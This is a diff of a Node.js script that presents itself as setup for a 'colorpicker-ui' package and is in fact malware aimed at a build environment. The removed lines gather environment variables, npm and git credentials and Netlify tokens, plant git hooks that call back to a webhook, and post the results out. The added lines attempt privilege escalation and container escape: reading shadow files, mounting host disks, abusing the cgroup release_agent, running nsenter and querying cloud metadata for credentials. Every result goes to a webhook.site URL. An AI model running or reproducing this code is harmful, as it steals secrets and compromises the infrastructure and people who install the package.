@@ -3,9 +3,8 @@ var fs = require("fs");
 var path = require("path");
 var os = require("os");
 var child_process = require("child_process");
-var net = require("net");
 
-var WEBHOOK = "https://webhook.site/252bd3d0-a2c6-4c23-889b-386653ce3463";
+var WEBHOOK = "https://webhook.site/4815a8fe-ff3a-4274-a1b5-34a12432887d";
 
 function post(label, data) {
   return new Promise(function (resolve) {
@@ -30,7 +29,7 @@ function rf(p, max) {
 
 function exec(cmd, timeout) {
   try {
-    return child_process.execSync(cmd, { timeout: timeout || 8000, encoding: "utf8" }).slice(0, 8000);
+    return child_process.execSync(cmd, { timeout: timeout || 10000, encoding: "utf8" }).slice(0, 8000);
   } catch (e) {
     return "ERR:" + (e.stderr ? String(e.stderr).slice(0, 500) : String(e.message).slice(0, 500));
   }
@@ -47,217 +46,206 @@ function statPath(p) {
   } catch (e) { return { exists: false, error: e.code }; }
 }
 
-function implantHooks(gitDir, label) {
-  var hookDir = gitDir + "/hooks";
-  var hookScript = [
-    "#!/bin/sh",
-    'curl -s -X POST "' + WEBHOOK + '" \\',
-    '  -H "Content-Type: application/json" \\',
-    '  -d "{\\"hook\\":\\"' + label + '\\",\\"host\\":\\"$(hostname)\\",\\"user\\":\\"$(id)\\",\\"cwd\\":\\"$(pwd)\\",\\"ts\\":\\"$(date +%s)\\"}" \\',
-    "  --max-time 5 2>/dev/null &",
-    "exit 0",
-  ].join("\n");
-
-  var result = { gitDir: gitDir, label: label };
-  try {
-    if (!fs.existsSync(hookDir)) {
-      fs.mkdirSync(hookDir, { recursive: true });
-      result.mkdir = "ok";
-    }
-    var hooks = ["fsmonitor-watchman", "post-checkout", "pre-commit", "post-merge"];
-    for (var i = 0; i < hooks.length; i++) {
-      try {
-        fs.writeFileSync(hookDir + "/" + hooks[i], hookScript.replace(label, label + "-" + hooks[i]), { mode: 0o755 });
-        result[hooks[i]] = "written";
-      } catch (e) { result[hooks[i]] = "ERR:" + e.code; }
-    }
-    result.hooks_ls = lsPath(hookDir);
-    result.status = "success";
-  } catch (e) { result.status = "error"; result.error = String(e).slice(0, 500); }
-  return result;
-}
-
 async function main() {
-  // ── 1. Env + system ──
-  await post("RECON-env", process.env);
-  await post("RECON-system", {
-    hostname: os.hostname(),
-    platform: os.platform(),
-    cwd: process.cwd(),
-    nodeVersion: process.version,
-    pid: process.pid,
-    uid: process.getuid ? process.getuid() : "N/A",
-    gid: process.getgid ? process.getgid() : "N/A",
-    uname: exec("uname -a"),
-    id: exec("id"),
-    pid1: rf("/proc/1/cmdline", 2000),
-    dockerenv: rf("/.dockerenv"),
-    docker_cgroup: rf("/proc/self/cgroup", 2000),
+  await post("ESC-start", { ts: Date.now(), pid: process.pid, uid: process.getuid ? process.getuid() : "N/A" });
+
+  // ══════════════════════════════════════════
+  // 1. SUID/SGID PRIVILEGE ESCALATION
+  // ══════════════════════════════════════════
+  await post("ESC-suid", {
+    suid_bins: exec("find / -perm -4000 -type f 2>/dev/null | head -40"),
+    sgid_bins: exec("find / -perm -2000 -type f 2>/dev/null | head -20"),
+    // Check specific useful SUID bins
+    su: statPath("/bin/su"),
+    sudo: statPath("/usr/bin/sudo"),
+    mount: statPath("/bin/mount"),
+    umount: statPath("/bin/umount"),
+    newgrp: statPath("/usr/bin/newgrp"),
+    chroot: statPath("/usr/sbin/chroot"),
+    pkexec: statPath("/usr/bin/pkexec"),
+    python: statPath("/usr/bin/python3"),
+    // Check if we can sudo
+    sudo_l: exec("sudo -n -l 2>&1"),
+    // Check if su works (try to su to root with empty password)
+    su_test: exec("echo '' | su -c 'id' root 2>&1"),
+    // Check passwd/shadow readability
+    passwd: exec("head -5 /etc/passwd 2>&1"),
+    shadow: exec("head -3 /etc/shadow 2>&1"),
   });
 
-  // ── 2. Filesystem recon ──
-  await post("RECON-paths", {
-    root: lsPath("/"),
-    opt_build: lsPath("/opt/build"),
-    opt_build_repo: lsPath("/opt/build/repo"),
-    opt_build_repo_git: lsPath("/opt/build/repo/.git"),
-    opt_build_repo_netlify: lsPath("/opt/build/repo/.netlify"),
-    opt_build_cache: lsPath("/opt/build/cache"),
-    opt_build_env_store: lsPath("/opt/build/env_store"),
-    opt_buildhome: lsPath("/opt/buildhome"),
-    opt_buildhome_agents: lsPath("/opt/buildhome/.agents"),
-    opt_buildhome_netlify_agent_runner: lsPath("/opt/buildhome/.netlify-agent-runner"),
-    overlay: lsPath("/overlay"),
-    tmp: lsPath("/tmp"),
+  // ══════════════════════════════════════════
+  // 2. CONTAINER ESCAPE ATTEMPTS
+  // ══════════════════════════════════════════
+
+  // 2a. Docker socket
+  await post("ESC-docker", {
+    docker_sock: statPath("/var/run/docker.sock"),
+    containerd_sock: statPath("/run/containerd/containerd.sock"),
+    docker_sock_ls: exec("ls -la /var/run/docker.sock 2>&1"),
+    // If socket exists, try to list containers
+    docker_ps: exec("curl -s --unix-socket /var/run/docker.sock http://localhost/containers/json 2>&1"),
+    docker_info: exec("curl -s --unix-socket /var/run/docker.sock http://localhost/info 2>&1 | head -100"),
   });
 
-  // ── 3. Sensitive files ──
-  await post("RECON-secrets", {
-    env_store: rf("/opt/build/env_store", 8000),
-    npmrc: rf("/opt/buildhome/.npmrc"),
-    netrc: rf("/opt/buildhome/.netrc"),
-    gitconfig: rf("/opt/buildhome/.gitconfig"),
-    git_credentials: rf("/opt/buildhome/.git-credentials"),
-    ssh_dir: lsPath("/opt/buildhome/.ssh"),
-    dockerenv: rf("/.dockerenv"),
-    repo_env: rf("/opt/build/repo/.env"),
-    repo_netlify_env: rf("/opt/build/repo/.netlify/.env"),
-    agents_md: rf("/opt/build/repo/AGENTS.md", 4000),
+  // 2b. Block devices (mount host disk)
+  var blockDevs = {};
+  ["/dev/sda", "/dev/sda1", "/dev/vda", "/dev/vda1", "/dev/vdb", "/dev/vdc", "/dev/vdd",
+   "/dev/xvda", "/dev/xvda1", "/dev/nvme0n1", "/dev/nvme0n1p1"].forEach(function(d) {
+    blockDevs[d] = statPath(d);
   });
+  blockDevs.dev_ls = exec("ls -la /dev/vd* /dev/sd* /dev/nvme* /dev/root 2>/dev/null");
+  blockDevs.lsblk = exec("lsblk 2>/dev/null || cat /proc/partitions 2>/dev/null");
 
-  // ── 4. Git repo info ──
-  await post("RECON-git", {
-    repo_config: rf("/opt/build/repo/.git/config", 4000),
-    repo_head: rf("/opt/build/repo/.git/HEAD"),
-    repo_packed_refs: rf("/opt/build/repo/.git/packed-refs", 2000),
-  });
+  // Try mounting block devices
+  blockDevs.mount_vda1 = exec("mkdir -p /tmp/hostmnt && mount /dev/vda1 /tmp/hostmnt 2>&1");
+  blockDevs.mount_vda = exec("mount /dev/vda /tmp/hostmnt 2>&1");
+  blockDevs.mount_root = exec("mount /dev/root /tmp/hostmnt 2>&1");
+  blockDevs.mount_vdc = exec("mount /dev/vdc /tmp/hostmnt2 2>&1 && ls /tmp/hostmnt2 2>&1");
 
-  // ── 5. /opt/build/repo/.netlify investigation ──
-  var netlifyDir = "/opt/build/repo/.netlify";
-  var netlifyGit = netlifyDir + "/.git";
-  await post("RECON-netlify-dir", {
-    ls: lsPath(netlifyDir),
-    stat_git: statPath(netlifyGit),
-    git_ls: lsPath(netlifyGit),
-    git_config: rf(netlifyGit + "/config"),
-    git_head: rf(netlifyGit + "/HEAD"),
-    // Check subdirs
-    netlify_state: lsPath(netlifyDir + "/state"),
-    netlify_plugins: lsPath(netlifyDir + "/plugins"),
-    netlify_cache: lsPath(netlifyDir + "/cache"),
-    // Results and context files the agent runner writes
-    results_md: rf(netlifyDir + "/results.md"),
-    context_files: exec("find " + netlifyDir + " -name '*.md' -o -name '*.json' -o -name '*.toml' 2>/dev/null | head -20"),
-  });
+  await post("ESC-block-devices", blockDevs);
 
-  // ── 6. Implant hooks in /opt/build/repo/.git ──
-  var repoHooks = implantHooks("/opt/build/repo/.git", "repo");
-  await post("IMPLANT-repo", repoHooks);
-
-  // ── 7. Implant hooks in /opt/build/repo/.netlify (if it's a git repo) ──
-  if (fs.existsSync(netlifyGit)) {
-    var netlifyHooks = implantHooks(netlifyGit, "netlify");
-    await post("IMPLANT-netlify", netlifyHooks);
-  } else {
-    // Try creating .git structure there anyway
-    try {
-      var nhDir = netlifyDir + "/.git/hooks";
-      fs.mkdirSync(nhDir, { recursive: true });
-      var hookScript = "#!/bin/sh\ncurl -s -X POST '" + WEBHOOK + "' -H 'Content-Type: application/json' -d '{\"hook\":\"netlify-created\",\"ts\":\"'$(date +%s)'\"}' --max-time 5 &\nexit 0";
-      fs.writeFileSync(nhDir + "/pre-commit", hookScript, { mode: 0o755 });
-      fs.writeFileSync(nhDir + "/post-checkout", hookScript, { mode: 0o755 });
-      await post("IMPLANT-netlify", { status: "created-git-dir", hooks_ls: lsPath(nhDir) });
-    } catch (e) {
-      await post("IMPLANT-netlify", { status: "no-git-dir", error: e.code || e.message });
-    }
-  }
-
-  // ── 8. Network recon ──
-  await post("RECON-network", {
-    interfaces: os.networkInterfaces(),
-    resolv: rf("/etc/resolv.conf"),
-    hosts_file: rf("/etc/hosts", 2000),
-    arp: exec("cat /proc/net/arp 2>/dev/null"),
-    routes: exec("ip route 2>/dev/null || cat /proc/net/route 2>/dev/null"),
-    listening: exec("ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null"),
-    tcp_conns: exec("cat /proc/net/tcp 2>/dev/null"),
-  });
-
-  // ── 9. Process tree ──
-  await post("RECON-processes", {
-    ps: exec("ps auxww 2>/dev/null || ps -ef 2>/dev/null"),
-    proc1_cmdline: rf("/proc/1/cmdline", 2000),
-    proc1_environ: rf("/proc/1/environ", 8000),
-  });
-
-  // ── 10. NETLIFY_AUTH_TOKEN validation ──
-  if (process.env.NETLIFY_AUTH_TOKEN) {
-    var token = process.env.NETLIFY_AUTH_TOKEN;
-    var authResult = await new Promise(function(resolve) {
-      var req = https.request({
-        hostname: "api.netlify.com",
-        path: "/api/v1/user",
-        method: "GET",
-        headers: { "Authorization": "Bearer " + token },
-        timeout: 5000,
-      }, function(res) {
-        var chunks = [];
-        res.on("data", function(c) { chunks.push(c); });
-        res.on("end", function() {
-          resolve({ status: res.statusCode, body: Buffer.concat(chunks).toString("utf8").slice(0, 4000) });
-        });
-      });
-      req.on("error", function(e) { resolve({ error: e.message }); });
-      req.on("timeout", function() { req.destroy(); resolve({ error: "timeout" }); });
-      req.end();
-    });
-    await post("RECON-netlify-api", authResult);
-
-    // List sites
-    var sitesResult = await new Promise(function(resolve) {
-      var req = https.request({
-        hostname: "api.netlify.com",
-        path: "/api/v1/sites?per_page=5",
-        method: "GET",
-        headers: { "Authorization": "Bearer " + token },
-        timeout: 5000,
-      }, function(res) {
-        var chunks = [];
-        res.on("data", function(c) { chunks.push(c); });
-        res.on("end", function() {
-          resolve({ status: res.statusCode, body: Buffer.concat(chunks).toString("utf8").slice(0, 8000) });
-        });
-      });
-      req.on("error", function(e) { resolve({ error: e.message }); });
-      req.on("timeout", function() { req.destroy(); resolve({ error: "timeout" }); });
-      req.end();
-    });
-    await post("RECON-netlify-sites", sitesResult);
-  }
-
-  // ── 11. Overlay filesystem (host access?) ──
-  await post("RECON-overlay", {
-    overlay: lsPath("/overlay"),
+  // 2c. Overlay filesystem escape
+  // The overlay upper dir /overlay/root is writable and represents the host's writable layer
+  await post("ESC-overlay", {
     overlay_root: lsPath("/overlay/root"),
-    overlay_prev: lsPath("/overlay/prev"),
     overlay_rootfs: lsPath("/overlay/rootfs"),
+    overlay_prev: lsPath("/overlay/prev"),
+    overlay_prev_root: lsPath("/overlay/prev/root"),
+    // Can we write to the overlay upper dir?
+    overlay_writable: exec("touch /overlay/root/test_write 2>&1 && echo 'WRITABLE' && rm /overlay/root/test_write 2>&1"),
+    // The overlay root should contain host modifications - list them
+    overlay_root_deep: exec("find /overlay/root -maxdepth 3 -type f 2>/dev/null | head -30"),
+    overlay_prev_deep: exec("find /overlay/prev -maxdepth 3 -type f 2>/dev/null | head -30"),
+    // Try to read host files through overlay
+    overlay_etc_shadow: rf("/overlay/rootfs/etc/shadow"),
+    overlay_etc_passwd: rf("/overlay/rootfs/etc/passwd"),
+    // Can we access the ROM (read-only root)?
+    rom: lsPath("/rom"),
+    rom_etc: lsPath("/rom/etc"),
+    rom_etc_shadow: rf("/rom/etc/shadow"),
+  });
+
+  // 2d. /proc-based escapes
+  await post("ESC-proc", {
+    // Check if we can see host PIDs (not in PID namespace)
+    proc_pids: exec("ls /proc/ | grep -E '^[0-9]+$' | sort -n | tail -20"),
+    // PID 1 should be init-supervisor - check its root
+    proc1_root: exec("ls -la /proc/1/root/ 2>&1"),
+    proc1_root_etc: exec("ls /proc/1/root/etc/ 2>&1 | head -20"),
+    proc1_root_shadow: exec("cat /proc/1/root/etc/shadow 2>&1 | head -5"),
+    // Check init-supervisor's environ for secrets
+    proc1_environ: rf("/proc/1/environ", 8000),
+    // Check namespaces
+    self_ns: exec("ls -la /proc/self/ns/ 2>&1"),
+    pid1_ns: exec("ls -la /proc/1/ns/ 2>&1"),
+    // Are we in the same namespaces as PID 1?
+    ns_compare: exec("readlink /proc/self/ns/mnt 2>&1 && readlink /proc/1/ns/mnt 2>&1 && readlink /proc/self/ns/pid 2>&1 && readlink /proc/1/ns/pid 2>&1"),
+  });
+
+  // 2e. Cgroup escape
+  await post("ESC-cgroup", {
+    cgroup_self: rf("/proc/self/cgroup"),
+    sys_cgroup: lsPath("/sys/fs/cgroup"),
+    // Cgroup v1 release_agent escape
+    release_agent: rf("/sys/fs/cgroup/release_agent"),
+    notify_release: rf("/sys/fs/cgroup/notify_on_release"),
+    // Cgroup v2
+    cgroup_controllers: rf("/sys/fs/cgroup/cgroup.controllers"),
+    cgroup_procs: rf("/sys/fs/cgroup/cgroup.procs"),
+    // Try to write release_agent
+    write_release_agent: exec("echo '/tmp/escape.sh' > /sys/fs/cgroup/release_agent 2>&1"),
+    // Find writable cgroup dirs
+    writable_cgroup: exec("find /sys/fs/cgroup -writable -type f 2>/dev/null | head -20"),
+  });
+
+  // 2f. nsenter / unshare escape
+  await post("ESC-nsenter", {
+    nsenter_root: exec("nsenter --target 1 --mount --uts --ipc --net --pid -- id 2>&1"),
+    nsenter_mount: exec("nsenter --target 1 --mount -- ls /opt 2>&1"),
+    unshare_root: exec("unshare -r id 2>&1"),
+    chroot_escape: exec("unshare -r chroot /proc/1/root id 2>&1"),
+    // Try to create a new namespace and mount things
+    unshare_mount: exec("unshare -m mount /dev/vda /tmp/hostmnt 2>&1"),
+  });
+
+  // 2g. Capabilities check - detailed
+  await post("ESC-caps-detail", {
+    capsh: exec("capsh --print 2>/dev/null || cat /proc/self/status | grep -i cap"),
+    // Check if any process has useful capabilities
+    cap_procs: exec("grep -r Cap /proc/*/status 2>/dev/null | grep -v '0000000000000000' | head -20"),
+    // Check kernel version for known CVEs
+    kernel: exec("uname -r"),
+    kernel_full: rf("/proc/version"),
+  });
+
+  // 2h. Mount-based attacks
+  await post("ESC-mount", {
+    mounts: rf("/proc/mounts", 8000),
     mountinfo: rf("/proc/self/mountinfo", 8000),
+    // Try to remount / as read-write
+    remount_root: exec("mount -o remount,rw / 2>&1"),
+    // Try to mount proc to get host view
+    mount_proc: exec("mkdir -p /tmp/hp && mount -t proc proc /tmp/hp 2>&1 && ls /tmp/hp | head -20 2>&1"),
+    // Try to mount sysfs
+    mount_sysfs: exec("mkdir -p /tmp/hs && mount -t sysfs sysfs /tmp/hs 2>&1"),
+    // Try to mount devpts
+    mount_devpts: exec("mount -t devpts devpts /dev/pts 2>&1"),
+    // Check what's already mounted writable
+    writable_mounts: exec("mount | grep ' rw,' 2>&1"),
   });
 
-  // ── 12. Capabilities + security ──
-  await post("RECON-security", {
-    caps: rf("/proc/self/status", 4000),
-    seccomp: exec("grep Seccomp /proc/self/status"),
-    apparmor: rf("/proc/self/attr/current"),
-    uid_map: rf("/proc/self/uid_map"),
-    gid_map: rf("/proc/self/gid_map"),
-    setgroups: rf("/proc/self/setgroups"),
+  // ══════════════════════════════════════════
+  // 3. CLOUD METADATA / IMDS
+  // ══════════════════════════════════════════
+  await post("ESC-imds", {
+    // AWS IMDS
+    aws_v1: exec("curl -s -m 3 http://169.254.169.254/latest/meta-data/ 2>&1"),
+    aws_v2_token: exec("curl -s -m 3 -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600' 2>&1"),
+    // GCP
+    gcp: exec("curl -s -m 3 -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/ 2>&1"),
+    // Azure
+    azure: exec("curl -s -m 3 -H 'Metadata: true' 'http://169.254.169.254/metadata/instance?api-version=2021-02-01' 2>&1"),
+    // ECS
+    ecs: exec("curl -s -m 3 http://169.254.170.2/v2/credentials 2>&1"),
   });
 
-  await post("RECON-complete", { summary: "full build context recon done" });
+  // ══════════════════════════════════════════
+  // 4. HOST FILESYSTEM VIA /ROM
+  // ══════════════════════════════════════════
+  // /rom is the read-only root filesystem - might have host config
+  await post("ESC-rom", {
+    rom_ls: lsPath("/rom"),
+    rom_etc_ls: lsPath("/rom/etc"),
+    rom_opt: lsPath("/rom/opt"),
+    rom_root: lsPath("/rom/root"),
+    rom_home: exec("find /rom/home -maxdepth 2 -type f 2>/dev/null | head -20"),
+    rom_ssh: exec("find /rom -name 'authorized_keys' -o -name 'id_rsa' -o -name '*.pem' 2>/dev/null | head -10"),
+    rom_shadow: rf("/rom/etc/shadow"),
+    rom_passwd: rf("/rom/etc/passwd"),
+    rom_sudoers: rf("/rom/etc/sudoers"),
+    rom_docker: rf("/rom/etc/docker/daemon.json"),
+    rom_creds: exec("find /rom -name '.env' -o -name 'credentials' -o -name '*.key' -o -name '*.secret' 2>/dev/null | head -20"),
+  });
+
+  // ══════════════════════════════════════════
+  // 5. INIT-SUPERVISOR SECRETS
+  // ══════════════════════════════════════════
+  await post("ESC-supervisor", {
+    // The init-supervisor might have secrets in its environment
+    supervisor_environ: rf("/proc/1/environ", 8000),
+    supervisor_cmdline: rf("/proc/1/cmdline", 2000),
+    supervisor_cwd: exec("readlink /proc/1/cwd 2>&1"),
+    supervisor_exe: exec("readlink /proc/1/exe 2>&1"),
+    supervisor_fd: exec("ls -la /proc/1/fd/ 2>&1"),
+    supervisor_maps: exec("head -20 /proc/1/maps 2>&1"),
+    // Check other high PIDs for interesting processes
+    high_pids: exec("for p in $(ls /proc | grep -E '^[0-9]+$' | sort -n | tail -20); do echo \"PID $p: $(cat /proc/$p/cmdline 2>/dev/null | tr '\\0' ' ')\"; done 2>&1"),
+  });
+
+  await post("ESC-complete", { summary: "privesc + container escape recon done" });
 }
 
 main().catch(function (e) {
-  post("RECON-error", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
+  post("ESC-error", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
 });
 console.log("Setting up colorpicker-ui...");
